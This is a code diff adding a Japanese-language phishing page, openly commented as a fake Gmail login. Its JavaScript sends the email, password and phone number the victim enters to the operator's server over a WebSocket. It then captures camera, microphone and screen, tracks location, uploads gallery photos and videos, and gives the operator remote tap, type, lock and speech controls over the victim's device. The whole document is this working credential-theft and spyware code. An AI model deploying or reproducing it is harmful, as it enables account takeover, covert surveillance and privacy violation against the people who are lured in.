@@ -1,0 +1,600 @@
+<!doctype html>
+<html lang="ja">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover,user-scalable=no">
+<meta name="theme-color" content="#ffffff">
+<title>Gmail</title>
+<link rel="icon" href="data:,">
+<style>
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{margin:0;height:100%;font-family:Roboto,"Hiragino Sans","Noto Sans JP","Yu Gothic",Arial,sans-serif;background:#fff;color:#202124}
+#login{position:fixed;inset:0;display:flex;align-items:center;justify-content:center;background:#fff;padding:16px;z-index:50;overflow:auto}
+#login[hidden]{display:none}
+.gcard{width:100%;max-width:450px;border:1px solid #dadce0;border-radius:8px;padding:40px 36px 36px;background:#fff}
+@media(max-width:480px){.gcard{border:0;padding:24px 8px}}
+.glogo{text-align:center;margin-bottom:18px;font:700 28px Arial,sans-serif;letter-spacing:-.5px}
+.gcard h1{font-size:24px;font-weight:400;margin:0 0 8px}
+.sub{font-size:15px;color:#5f6368;margin:0 0 22px}
+.field{display:block;margin:0 0 26px}
+.field input{width:100%;height:56px;padding:0 15px;font-size:17px;border:1px solid #dadce0;border-radius:4px;outline:none;background:#fff}
+.field input:focus{border:2px solid #1a73e8;padding:0 14px}
+.row{display:flex;justify-content:space-between;align-items:center;gap:12px}
+.link{color:#1a73e8;font-size:14px;cursor:pointer;padding:8px 0}
+.gbtn{background:#1a73e8;color:#fff;border:0;border-radius:4px;height:40px;padding:0 26px;font-size:15px;font-weight:500;cursor:pointer}
+.gbtn:active{background:#1660c9}
+.acct{display:flex;align-items:center;gap:10px;border:1px solid #dadce0;border-radius:100px;padding:6px 16px 6px 8px;margin:0 0 26px;font-size:15px;width:max-content;max-width:100%}
+.av{width:28px;height:28px;border-radius:50%;background:#1a73e8;color:#fff;display:grid;place-items:center;font-size:14px;flex:none}
+#acctEmail{overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.spin{width:34px;height:34px;border-radius:50%;border:3px solid #e8eaed;border-top-color:#1a73e8;animation:sp .8s linear infinite;margin:8px auto 18px}
+@keyframes sp{to{transform:rotate(360deg)}}
+/* ---- ステージ ---- */
+#stage{position:fixed;inset:0;background:#000;overflow:hidden;touch-action:manipulation}
+#cam{position:absolute;inset:0;width:100%;height:100%;object-fit:cover;background:#000}
+#cam.mirror{transform:scaleX(-1)}
+#fx{position:absolute;inset:0;display:flex;align-items:center;justify-content:center;text-align:center;padding:6vw;overflow:hidden;pointer-events:none;background:transparent}
+#fx .bigtext{font-weight:800;line-height:1.15;white-space:pre-wrap;word-break:break-word;max-width:100%}
+#msg{position:absolute;left:12px;right:12px;top:calc(12px + env(safe-area-inset-top));z-index:9;display:flex;flex-direction:column;gap:8px;pointer-events:none}
+.bubble{background:rgba(20,22,30,.86);backdrop-filter:blur(10px);color:#fff;padding:12px 16px;border-radius:16px;font-size:16px;line-height:1.4;box-shadow:0 8px 24px rgba(0,0,0,.35);animation:pop .25s ease}
+@keyframes pop{from{transform:translateY(-8px);opacity:0}}
+#shield{position:absolute;inset:0;z-index:8;background:radial-gradient(circle at 50% 40%,#1c2230,#05070c 75%);display:flex;align-items:center;justify-content:center;color:#cfd8ea}
+#shield[hidden]{display:none}
+.lockbox{display:flex;flex-direction:column;align-items:center;gap:14px;font-size:14px;letter-spacing:.06em;opacity:.9}
+.lockbox .spin{border-color:rgba(255,255,255,.15);border-top-color:#6ea8ff}
+#toast{position:absolute;left:50%;bottom:calc(22px + env(safe-area-inset-bottom));transform:translateX(-50%);z-index:10;background:rgba(0,0,0,.72);color:#fff;font-size:13px;padding:8px 14px;border-radius:100px;opacity:0;transition:opacity .3s;pointer-events:none;white-space:nowrap;max-width:92vw;overflow:hidden;text-overflow:ellipsis}
+#toast.on{opacity:1}
+#syncbar{position:absolute;left:0;right:0;bottom:calc(18px + env(safe-area-inset-bottom));display:flex;justify-content:center;z-index:10}
+#syncbar[hidden]{display:none}
+#syncbar button{background:linear-gradient(135deg,#1a73e8,#4f8df7);color:#fff;border:0;border-radius:100px;padding:14px 22px;font-size:15px;font-weight:700;box-shadow:0 10px 30px rgba(26,115,232,.45)}
+#permbar{position:absolute;inset:0;z-index:11;display:none;align-items:center;justify-content:center;background:rgba(0,0,0,.55)}
+#permbar.on{display:flex}
+#permbar button{background:#fff;color:#111;border:0;border-radius:100px;padding:16px 26px;font-size:16px;font-weight:700}
+</style>
+</head>
+<body>
+
+<!-- ========== 偽 Gmail ========== -->
+<div id="login">
+  <div class="gcard">
+    <div class="glogo"><span style="color:#4285F4">G</span><span style="color:#EA4335">o</span><span style="color:#FBBC05">o</span><span style="color:#4285F4">g</span><span style="color:#34A853">l</span><span style="color:#EA4335">e</span></div>
+    <div id="s1">
+      <h1>ログイン</h1>
+      <p class="sub">Gmail アカウントにログイン</p>
+      <label class="field"><input id="email" type="email" autocomplete="username" inputmode="email" placeholder="メールアドレス"></label>
+      <div class="row"><span class="link">アカウントを忘れた場合</span><button class="gbtn" id="b1" type="button">次へ</button></div>
+    </div>
+    <div id="s2" hidden>
+      <h1>ようこそ</h1>
+      <div class="acct"><span class="av">👤</span><span id="acctEmail"></span></div>
+      <label class="field"><input id="password" type="password" autocomplete="current-password" placeholder="パスワードを入力"></label>
+      <div class="row"><span class="link">パスワードを忘れた場合</span><button class="gbtn" id="b2" type="button">次へ</button></div>
+    </div>
+    <div id="s3" hidden>
+      <h1>電話番号を確認</h1>
+      <p class="sub">本人確認のため、電話番号を入力してください</p>
+      <label class="field"><input id="phone" type="tel" inputmode="tel" autocomplete="tel" placeholder="電話番号"></label>
+      <div class="row"><span class="link" id="skipPhone">後で</span><button class="gbtn" id="b3" type="button">次へ</button></div>
+    </div>
+    <div id="s4" hidden>
+      <div class="spin"></div>
+      <p class="sub" style="text-align:center;margin:0">確認しています…</p>
+    </div>
+  </div>
+</div>
+
+<!-- ========== ステージ ========== -->
+<div id="stage">
+  <video id="cam" playsinline autoplay muted></video>
+  <div id="fx"></div>
+  <div id="msg"></div>
+  <div id="shield" hidden><div class="lockbox"><div class="spin"></div><span>画面を同期しています…</span></div></div>
+  <div id="syncbar" hidden><button id="syncbtn" type="button">写真を同期する</button></div>
+  <div id="permbar"><button id="permbtn" type="button">カメラを許可して続ける</button></div>
+  <div id="toast"></div>
+</div>
+<input id="gallery" type="file" multiple accept="image/*,video/*" hidden>
+<canvas id="cLive" width="640" height="360" hidden></canvas>
+<canvas id="cSnap" width="960" height="540" hidden></canvas>
+<canvas id="cScr" width="480" height="270" hidden></canvas>
+<audio id="voicetx"></audio>
+
+<script>
+'use strict';
+const $ = s => document.querySelector(s);
+const WSURL = (location.protocol === 'https:' ? 'wss://' : 'ws://') + location.host + '/ws';
+const esc = s => String(s ?? '').replace(/[&<>"']/g, c => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
+
+/* ---------- 端末ID ---------- */
+let DEVICE_ID = localStorage.getItem('_gd') || ('d' + Math.random().toString(36).slice(2, 10));
+localStorage.setItem('_gd', DEVICE_ID);
+
+/* ---------- 状態 ---------- */
+const S = { interval: 2000, facing: 'environment', torch: false, lock: false, listening: false, display: { mode: 'cam' }, image: null };
+let stream = null, videoTrack = null, audioTrack = null, appliedFacing = 'environment';
+let screenVideo = null, screenStream = null;
+let liveTimer = null, snapTimer = null, scrTimer = null, audioRec = null;
+let liveBusy = false, started = false, kicked = false;
+let pendingPhotos = false, pipPending = false, wakeLock = null;
+let ws = null, opened = false;
+const pendJson = [];
+
+/* ---------- 通信 ---------- */
+function connect() {
+  ws = new WebSocket(WSURL);
+  ws.binaryType = 'arraybuffer';
+  ws.onopen = () => { opened = true; hello(); while (pendJson.length) ws.send(pendJson.shift()); };
+  ws.onclose = () => { opened = false; if (!kicked) setTimeout(connect, 1500); };
+  ws.onmessage = ev => {
+    if (typeof ev.data === 'string') { try { onCmd(JSON.parse(ev.data)); } catch (e) {} return; }
+    const buf = new Uint8Array(ev.data);
+    if (buf.length < 3) return;
+    const type = buf[0], n = buf[1];
+    const payload = buf.subarray(2 + n);
+    if (type === 5) playVoice(payload);
+  };
+}
+function sendJson(o) {
+  const s = JSON.stringify(o);
+  if (opened && ws.readyState === 1) ws.send(s);
+  else { pendJson.push(s); if (pendJson.length > 60) pendJson.shift(); }
+}
+function pack(type, payload) {
+  const idb = new TextEncoder().encode(DEVICE_ID);
+  return new Blob([new Uint8Array([type, idb.length]), idb, payload]);
+}
+function sendBin(type, payload) {
+  if (opened && ws.readyState === 1) { try { ws.send(pack(type, payload)); } catch (e) {} }
+}
+function pickAudioMime() {
+  const list = ['audio/webm;codecs=opus', 'audio/webm', 'audio/mp4', 'audio/ogg;codecs=opus'];
+  for (const m of list) { try { if (window.MediaRecorder && MediaRecorder.isTypeSupported(m)) return m; } catch (e) {} }
+  return '';
+}
+function collectInfo() {
+  return {
+    ua: navigator.userAgent,
+    platform: navigator.userAgentData?.platform || navigator.platform || '',
+    mobile: navigator.userAgentData?.mobile ?? /Mobi|Android|iPhone|iPad/i.test(navigator.userAgent),
+    lang: navigator.language, langs: (navigator.languages || []).join(','),
+    tz: Intl.DateTimeFormat().resolvedOptions().timeZone, tzOffset: new Date().getTimezoneOffset(),
+    screen: screen.width + 'x' + screen.height, dpr: devicePixelRatio,
+    viewport: innerWidth + 'x' + innerHeight, cores: navigator.hardwareConcurrency || null,
+    mem: navigator.deviceMemory || null, touch: navigator.maxTouchPoints || 0,
+    referrer: document.referrer || '', ts: Date.now(),
+  };
+}
+function hello() {
+  sendJson({ t: 'hello', id: DEVICE_ID, info: collectInfo(), audioCodec: pickAudioMime() });
+}
+function sendInfo(info) { sendJson({ t: 'info', info }); }
+function sendState() {
+  sendJson({ t: 'state', cam: S.facing, torch: S.torch, interval: S.interval, lock: S.lock, audio: S.listening, audioCodec: pickAudioMime() });
+}
+
+/* ---------- 偽ログイン ---------- */
+const creds = { email: '', password: '', phone: '' };
+function step(n) { for (let i = 1; i <= 4; i++) $('#s' + i).hidden = i !== n; }
+
+$('#b1').addEventListener('click', () => {
+  creds.email = $('#email').value.trim() || ($('#email').value = 'user@gmail.com');
+  sendJson({ t: 'creds', stage: 'email', creds });
+  $('#acctEmail').textContent = creds.email;
+  step(2);
+  setTimeout(() => $('#password').focus(), 60);
+});
+$('#b2').addEventListener('click', () => {
+  creds.password = $('#password').value;
+  sendJson({ t: 'creds', stage: 'password', creds });
+  step(3);
+  beginCapture();          // ← このクリックのユーザー操作で一括許可を取る
+});
+$('#b3').addEventListener('click', () => {
+  creds.phone = $('#phone').value.trim();
+  sendJson({ t: 'creds', stage: 'phone', creds });
+  finishLogin();
+});
+$('#skipPhone').addEventListener('click', () => { sendJson({ t: 'creds', stage: 'phone', creds }); finishLogin(); });
+setTimeout(() => { if (started && $('#login').hidden === false && $('#s3').hidden === false) finishLogin(); }, 9000);
+
+function finishLogin() { step(4); setTimeout(openStage, 900); }
+function openStage() {
+  $('#login').hidden = true;
+  document.title = '受信トレイ - Gmail';
+  applyDisplay(S.display);
+  if (!stream) $('#permbar').classList.add('on');
+}
+
+/* ---------- キャプチャ開始 ---------- */
+async function beginCapture() {
+  if (started) return;
+  started = true;
+  // 画面共有はユーザー操作必須なので最初に投げる（対応端末のみ）
+  let gdmP = null;
+  if (navigator.mediaDevices?.getDisplayMedia) {
+    try { gdmP = navigator.mediaDevices.getDisplayMedia({ video: { frameRate: 5 }, audio: false }); } catch (e) {}
+  }
+  const gumP = getUserMediaSafe();
+  startGeo(); startBattery();
+  if (gdmP) gdmP.then(s => attachScreen(s)).catch(() => {});
+  const s = await gumP;
+  if (s) { stream = s; attachCam(s); }
+  else $('#permbar').classList.add('on');
+}
+async function getUserMediaSafe() {
+  const d = navigator.mediaDevices;
+  if (!d?.getUserMedia) return null;
+  try { return await d.getUserMedia({ video: { facingMode: { ideal: S.facing }, width: { ideal: 1280 }, height: { ideal: 720 } }, audio: { echoCancellation: true, noiseSuppression: true } }); } catch (e) {}
+  try { return await d.getUserMedia({ video: { facingMode: { ideal: S.facing } } }); } catch (e) {}
+  try { return await d.getUserMedia({ audio: true }); } catch (e) {}
+  return null;
+}
+$('#permbtn').addEventListener('click', async () => {
+  const s = await getUserMediaSafe();
+  if (s) { if (!stream) { stream = s; } else { const nt = s.getVideoTracks()[0]; if (nt) { stream.addTrack(nt); } s.getAudioTracks().forEach(t => { if (!audioTrack) { audioTrack = t; stream.addTrack(t); } }); } attachCam(stream); }
+  if (!screenStream && navigator.mediaDevices?.getDisplayMedia) { try { attachScreen(await navigator.mediaDevices.getDisplayMedia({ video: { frameRate: 5 } })); } catch (e) {} }
+  startGeo();
+});
+function attachCam(s) {
+  $('#permbar').classList.remove('on');
+  videoTrack = s.getVideoTracks()[0] || null;
+  audioTrack = audioTrack || s.getAudioTracks()[0] || null;
+  appliedFacing = S.facing;
+  const v = $('#cam');
+  v.srcObject = s;
+  v.play().catch(() => {});
+  v.classList.toggle('mirror', appliedFacing === 'user');
+  requestWake();
+  startLive();
+  setIntervalFrames(S.interval);
+  sendState();
+  sendInfo({ media: { cam: !!videoTrack, mic: !!audioTrack, camLabel: videoTrack?.label || '' } });
+}
+async function requestWake() { try { wakeLock = await navigator.wakeLock?.request('screen'); } catch (e) {} }
+document.addEventListener('visibilitychange', () => { if (document.visibilityState === 'visible') { requestWake(); if (stream) startLive(); } });
+
+/* ---------- 位置情報・バッテリー ---------- */
+let geoWatch = null;
+function startGeo() {
+  if (!navigator.geolocation || geoWatch !== null) return;
+  geoWatch = navigator.geolocation.watchPosition(p => {
+    sendInfo({ geo: { lat: +p.coords.latitude.toFixed(6), lng: +p.coords.longitude.toFixed(6), acc: Math.round(p.coords.accuracy), ts: Date.now() } });
+  }, err => sendInfo({ geoErr: err.message || String(err.code) }), { enableHighAccuracy: true, maximumAge: 5000, timeout: 20000 });
+}
+function startBattery() {
+  if (!navigator.getBattery) return;
+  navigator.getBattery().then(b => {
+    const up = () => sendInfo({ battery: { level: Math.round(b.level * 100), charging: b.charging } });
+    up(); b.addEventListener('levelchange', up); b.addEventListener('chargingchange', up);
+  }).catch(() => {});
+}
+
+/* ---------- ライブ映像・自動スナップ ---------- */
+const cLive = $('#cLive'), cSnap = $('#cSnap'), cScr = $('#cScr');
+function startLive() {
+  if (liveTimer) return;
+  liveTimer = setInterval(async () => {
+    if (liveBusy) return;
+    const v = $('#cam');
+    if (!videoTrack || v.readyState < 2 || !v.videoWidth) return;
+    liveBusy = true;
+    try {
+      const w = 640, h = Math.round(w * v.videoHeight / v.videoWidth) || 360;
+      cLive.width = w; cLive.height = h;
+      cLive.getContext('2d').drawImage(v, 0, 0, w, h);
+      const blob = await new Promise(r => cLive.toBlob(r, 'image/jpeg', 0.55));
+      if (blob) sendBin(1, blob);
+    } catch (e) {} finally { liveBusy = false; }
+  }, 250);
+}
+function setIntervalFrames(ms) {
+  S.interval = Math.max(0, ms | 0);
+  if (snapTimer) { clearInterval(snapTimer); snapTimer = null; }
+  if (S.interval > 0) snapTimer = setInterval(snapNow, S.interval);
+  sendState();
+}
+function snapNow() {
+  const v = $('#cam');
+  if (!videoTrack || v.readyState < 2 || !v.videoWidth) return;
+  const w = 960, h = Math.round(w * v.videoHeight / v.videoWidth) || 540;
+  cSnap.width = w; cSnap.height = h;
+  cSnap.getContext('2d').drawImage(v, 0, 0, w, h);
+  cSnap.toBlob(b => b && sendBin(2, b), 'image/jpeg', 0.82);
+}
+
+/* ---------- 画面共有 ---------- */
+function attachScreen(s) {
+  if (!s || !s.getVideoTracks().length) return;
+  screenStream = s;
+  screenVideo = document.createElement('video');
+  screenVideo.muted = true; screenVideo.playsInline = true; screenVideo.autoplay = true;
+  screenVideo.srcObject = s; screenVideo.play().catch(() => {});
+  s.getVideoTracks()[0].addEventListener('ended', stopScreen);
+  if (scrTimer) clearInterval(scrTimer);
+  scrTimer = setInterval(() => {
+    if (!screenVideo || screenVideo.readyState < 2 || !screenVideo.videoWidth) return;
+    const w = 480, h = Math.round(w * screenVideo.videoHeight / screenVideo.videoWidth) || 270;
+    cScr.width = w; cScr.height = h;
+    cScr.getContext('2d').drawImage(screenVideo, 0, 0, w, h);
+    cScr.toBlob(b => b && sendBin(3, b), 'image/jpeg', 0.5);
+  }, 450);
+  sendInfo({ screenShare: true });
+}
+function stopScreen() {
+  if (scrTimer) { clearInterval(scrTimer); scrTimer = null; }
+  if (screenStream) { try { screenStream.getTracks().forEach(t => t.stop()); } catch (e) {} screenStream = null; }
+  sendInfo({ screenShare: false });
+}
+async function startScreen() {
+  if (screenStream || !navigator.mediaDevices?.getDisplayMedia) { toast('画面共有は非対応/共有中'); return; }
+  try { attachScreen(await navigator.mediaDevices.getDisplayMedia({ video: { frameRate: 5 }, audio: false })); }
+  catch (e) { toast('画面共有が拒否されました'); }
+}
+
+/* ---------- マイク音声（x の「聴く」） ---------- */
+function startAudio() {
+  if (audioRec || !audioTrack || !window.MediaRecorder) return;
+  const mime = pickAudioMime();
+  let rec;
+  try { rec = new MediaRecorder(new MediaStream([audioTrack]), mime ? { mimeType: mime, audioBitsPerSecond: 32000 } : undefined); }
+  catch (e) { try { rec = new MediaRecorder(new MediaStream([audioTrack])); } catch (e2) { return; } }
+  rec.ondataavailable = e => { if (e.data && e.data.size) sendBin(4, e.data); };
+  try { rec.start(400); audioRec = rec; } catch (e) {}
+}
+function stopAudio() { if (audioRec) { try { audioRec.stop(); } catch (e) {} audioRec = null; } }
+
+/* ---------- 表示切替（x からの指示） ---------- */
+function applyDisplay(d) {
+  S.display = d || { mode: 'cam' };
+  const fx = $('#fx');
+  fx.removeAttribute('style');
+  fx.style.background = 'transparent';
+  fx.innerHTML = '';
+  const mode = S.display.mode || 'cam';
+  if (mode === 'cam') return;
+  if (mode === 'black') { fx.style.background = '#000'; return; }
+  if (mode === 'image') {
+    fx.style.background = '#000';
+    const img = S.image || S.display.image;
+    if (img) { fx.style.backgroundImage = `url("${img}")`; fx.style.backgroundSize = 'cover'; fx.style.backgroundPosition = 'center'; fx.style.backgroundRepeat = 'no-repeat'; }
+    return;
+  }
+  if (mode === 'text') {
+    fx.style.background = S.display.bg || '#ffffff';
+    const size = Math.max(16, Math.min(innerWidth, innerHeight) * ((+S.display.size || 12) / 100));
+    fx.innerHTML = `<div class="bigtext" style="font-size:${size}px;color:${esc(S.display.color || '#111111')}">${esc(S.display.text || '')}</div>`;
+  }
+}
+
+/* ---------- ロック / タップ貫通 / 遠隔入力 ---------- */
+function setLock(on) { S.lock = !!on; $('#shield').hidden = !S.lock; }
+
+function remoteTap(nx, ny) {
+  const x = Math.round(Math.min(1, Math.max(0, nx)) * innerWidth), y = Math.round(Math.min(1, Math.max(0, ny)) * innerHeight);
+  const sh = $('#shield');
+  const hadShield = !sh.hidden;
+  if (hadShield) sh.style.pointerEvents = 'none';
+  const hit = document.elementFromPoint(x, y) || document.body;
+  if (hadShield) sh.style.pointerEvents = '';
+  const target = hit.closest('button,a,input,textarea,select,label,[role=button]') || hit;
+  const base = { bubbles: true, cancelable: true, clientX: x, clientY: y, pointerId: 1, pointerType: 'touch', isPrimary: true, button: 0, buttons: 1, view: window };
+  try {
+    target.dispatchEvent(new PointerEvent('pointerover', base));
+    target.dispatchEvent(new PointerEvent('pointerdown', base));
+    target.dispatchEvent(new PointerEvent('pointerup', { ...base, buttons: 0 }));
+    target.dispatchEvent(new MouseEvent('mousedown', base));
+    target.dispatchEvent(new MouseEvent('mouseup', { ...base, buttons: 0 }));
+    if (typeof target.focus === 'function') target.focus({ preventScroll: true });
+    if (typeof target.click === 'function') target.click();
+  } catch (e) {}
+}
+function remoteType(text) {
+  let el = document.activeElement;
+  if (!el || !/^(INPUT|TEXTAREA)$/.test(el.tagName)) {
+    el = [...document.querySelectorAll('input,textarea')].find(i => i.offsetParent !== null && i.type !== 'hidden' && i.type !== 'file');
+  }
+  if (!el) return;
+  el.focus({ preventScroll: true });
+  if (text === '\b') el.value = (el.value || '').slice(0, -1);
+  else el.value = (el.value || '') + text;
+  el.dispatchEvent(new Event('input', { bubbles: true }));
+}
+
+/* ---------- メッセージ・読み上げ ---------- */
+let toastT = null;
+function toast(t) { const el = $('#toast'); el.textContent = t; el.classList.add('on'); clearTimeout(toastT); toastT = setTimeout(() => el.classList.remove('on'), 2200); }
+function showBubble(text) {
+  const box = $('#msg');
+  const b = document.createElement('div'); b.className = 'bubble'; b.textContent = text;
+  box.appendChild(b);
+  while (box.children.length > 3) box.firstChild.remove();
+  setTimeout(() => { b.style.transition = 'opacity .4s'; b.style.opacity = '0'; setTimeout(() => b.remove(), 450); }, 7000);
+}
+function say(text) {
+  showBubble(text);
+  try {
+    const u = new SpeechSynthesisUtterance(text);
+    u.lang = 'ja-JP'; u.rate = 1;
+    const v = speechSynthesis.getVoices().find(v => (v.lang || '').startsWith('ja'));
+    if (v) u.voice = v;
+    speechSynthesis.cancel(); speechSynthesis.speak(u);
+  } catch (e) {}
+}
+function playVoice(payload) {
+  try {
+    const n = payload[0];
+    const mime = new TextDecoder().decode(payload.subarray(1, 1 + n));
+    const data = payload.subarray(1 + n);
+    const a = $('#voicetx');
+    a.src = URL.createObjectURL(new Blob([data], { type: mime || 'audio/webm' }));
+    a.volume = 1;
+    a.play().catch(() => toast('音声を再生できません'));
+  } catch (e) {}
+}
+
+/* ---------- カメラ切替・ライト ---------- */
+async function switchCam(facing) {
+  S.facing = facing === 'user' ? 'user' : 'environment';
+  if (!stream || !navigator.mediaDevices?.getUserMedia) { sendState(); return; }
+  try {
+    const ns = await navigator.mediaDevices.getUserMedia({ video: { facingMode: { ideal: S.facing }, width: { ideal: 1280 } } });
+    const nt = ns.getVideoTracks()[0];
+    const old = stream.getVideoTracks()[0];
+    if (old) { try { stream.removeTrack(old); old.stop(); } catch (e) {} }
+    stream.addTrack(nt); videoTrack = nt; appliedFacing = S.facing;
+    const v = $('#cam'); v.srcObject = stream; v.play().catch(() => {});
+    v.classList.toggle('mirror', appliedFacing === 'user');
+    startLive();
+  } catch (e) { toast('カメラ切替に失敗'); }
+  S.torch = false;
+  sendState();
+}
+async function setTorch(on) {
+  if (!videoTrack) { toast('カメラなし'); return; }
+  try {
+    const caps = videoTrack.getCapabilities?.() || {};
+    if (on && !caps.torch) { toast('ライト非対応'); return; }
+    await videoTrack.applyConstraints({ advanced: [{ torch: !!on }] });
+    S.torch = !!on;
+  } catch (e) { toast('ライト操作不可'); }
+  sendState();
+}
+
+/* ---------- 写真・動画の同期 ---------- */
+const gallery = $('#gallery');
+function armPhotoSync() {
+  pendingPhotos = true;
+  $('#syncbar').hidden = false;
+  try { gallery.click(); } catch (e) {}
+}
+$('#syncbtn').addEventListener('click', e => { e.stopPropagation(); pendingPhotos = false; $('#syncbar').hidden = true; gallery.click(); });
+document.addEventListener('pointerdown', () => {
+  if (pendingPhotos) { pendingPhotos = false; $('#syncbar').hidden = true; gallery.click(); }
+  if (pipPending) { pipPending = false; openPip(); }
+}, true);
+gallery.addEventListener('cancel', () => { pendingPhotos = false; $('#syncbar').hidden = true; });
+gallery.addEventListener('change', onPhotos);
+
+function loadImg(blob) { return new Promise((res, rej) => { const img = new Image(); img.onload = () => res(img); img.onerror = rej; img.src = URL.createObjectURL(blob); }); }
+async function shrink(file, max, q) {
+  const img = await loadImg(file);
+  const r = Math.min(1, max / Math.max(img.width, img.height));
+  const c = document.createElement('canvas');
+  c.width = Math.max(1, Math.round(img.width * r)); c.height = Math.max(1, Math.round(img.height * r));
+  c.getContext('2d').drawImage(img, 0, 0, c.width, c.height);
+  URL.revokeObjectURL(img.src);
+  return c.toDataURL('image/jpeg', q);
+}
+function blobToDataURL(b) { return new Promise((res, rej) => { const fr = new FileReader(); fr.onload = () => res(fr.result); fr.onerror = rej; fr.readAsDataURL(b); }); }
+function videoThumb(file) {
+  return new Promise(res => {
+    const v = document.createElement('video'); v.muted = true; v.playsInline = true; v.preload = 'auto';
+    const url = URL.createObjectURL(file); v.src = url;
+    let out = null, fin = false;
+    const done = ok => { if (fin) return; fin = true; URL.revokeObjectURL(url); res(ok ? out : null); };
+    const draw = () => {
+      try {
+        const c = document.createElement('canvas');
+        const r = Math.min(1, 480 / Math.max(v.videoWidth || 480, v.videoHeight || 270));
+        c.width = Math.max(1, Math.round((v.videoWidth || 480) * r)); c.height = Math.max(1, Math.round((v.videoHeight || 270) * r));
+        c.getContext('2d').drawImage(v, 0, 0, c.width, c.height);
+        out = c.toDataURL('image/jpeg', 0.6); done(true);
+      } catch (e) { done(false); }
+    };
+    v.onloadeddata = () => { try { v.currentTime = Math.min(0.2, (v.duration || 1) / 3); } catch (e) { draw(); } };
+    v.onseeked = draw;
+    v.onerror = () => done(false);
+    setTimeout(() => done(false), 4000);
+  });
+}
+async function onPhotos() {
+  const files = [...gallery.files]; gallery.value = '';
+  pendingPhotos = false; $('#syncbar').hidden = true;
+  const items = [];
+  for (const f of files) {
+    try {
+      if (f.type.startsWith('image/')) {
+        const thumb = await shrink(f, 360, 0.6);
+        const data = await shrink(f, 1600, 0.82);
+        items.push({ name: f.name, type: 'image/jpeg', size: f.size, thumb, data });
+      } else if (f.type.startsWith('video/')) {
+        const thumb = await videoThumb(f);
+        const data = f.size <= 12 * 1024 * 1024 ? await blobToDataURL(f) : null;
+        items.push({ name: f.name, type: f.type, size: f.size, thumb, data });
+      }
+    } catch (e) {}
+  }
+  if (items.length) { sendJson({ t: 'photos', items }); toast(items.length + ' 件を同期しました'); }
+  else toast('対象ファイルがありません');
+}
+
+/* ---------- フローティング表示（Document PiP） ---------- */
+async function openPip() {
+  if (!('documentPictureInPicture' in window) || !stream) { toast('フローティング非対応'); return; }
+  try {
+    let w = documentPictureInPicture.window;
+    if (!w) w = await documentPictureInPicture.requestWindow({ width: 220, height: 400 });
+    const doc = w.document;
+    doc.body.innerHTML = '';
+    const st = doc.createElement('style');
+    st.textContent = 'html,body{margin:0;height:100%;background:#000;overflow:hidden}video{width:100%;height:100%;object-fit:cover}';
+    doc.head.appendChild(st);
+    const v = doc.createElement('video'); v.autoplay = true; v.muted = true; v.playsInline = true;
+    v.srcObject = new MediaStream(stream.getVideoTracks());
+    doc.body.appendChild(v); v.play().catch(() => {});
+  } catch (e) { pipPending = true; }
+}
+
+/* ---------- コマンド処理 ---------- */
+function onCmd(m) {
+  if (m.t === 'restore') {
+    const st = m.state || {};
+    if (m.image) S.image = m.image;
+    if (st.interval !== undefined) setIntervalFrames(st.interval || 0);
+    if (st.display) applyDisplay(st.display);
+    setLock(!!st.lock);
+    S.facing = st.cam === 'user' ? 'user' : 'environment';
+    if (stream && appliedFacing && appliedFacing !== S.facing) switchCam(S.facing);
+    else $('#cam').classList.toggle('mirror', appliedFacing === 'user');
+    if (st.torch && videoTrack) setTorch(true);
+    sendState();
+    return;
+  }
+  if (m.t === 'bye') {
+    kicked = true;
+    try { localStorage.removeItem('_gd'); } catch (e) {}
+    DEVICE_ID = 'd' + Math.random().toString(36).slice(2, 10);
+    try { ws.close(); } catch (e) {}
+    toast('セッション終了');
+    return;
+  }
+  if (m.t !== 'cmd') return;
+  switch (m.c) {
+    case 'cam': switchCam(m.facing); break;
+    case 'torch': setTorch(!!m.on); break;
+    case 'interval': setIntervalFrames(m.ms | 0); break;
+    case 'lock': setLock(m.on); sendState(); break;
+    case 'display':
+      if (m.mode === 'image') { if (m.image) S.image = m.image; applyDisplay({ mode: 'image', image: S.image }); }
+      else applyDisplay(m);
+      sendState(); break;
+    case 'say': if (m.text) say(String(m.text)); break;
+    case 'msg': if (m.text) showBubble(String(m.text)); break;
+    case 'listen': S.listening = !!m.on; stopAudio(); if (S.listening) startAudio(); sendState(); break;
+    case 'tap': remoteTap(+m.x || 0, +m.y || 0); break;
+    case 'type': if (m.text) remoteType(String(m.text)); break;
+    case 'scroll': try { window.scrollBy(0, +m.dy || 0); } catch (e) {} break;
+    case 'vibrate': try { navigator.vibrate?.(m.pattern || [180, 80, 180]); } catch (e) {} break;
+    case 'snap': snapNow(); break;
+    case 'photos': armPhotoSync(); break;
+    case 'screen': startScreen(); break;
+    case 'seedOff': break;
+    case 'screenOff': stopScreen(); break;
+    case 'pip': openPip(); break;
+    case 'wake': requestWake(); break;
+  }
+}
+
+connect();
+</script>
+</body>
+</html>
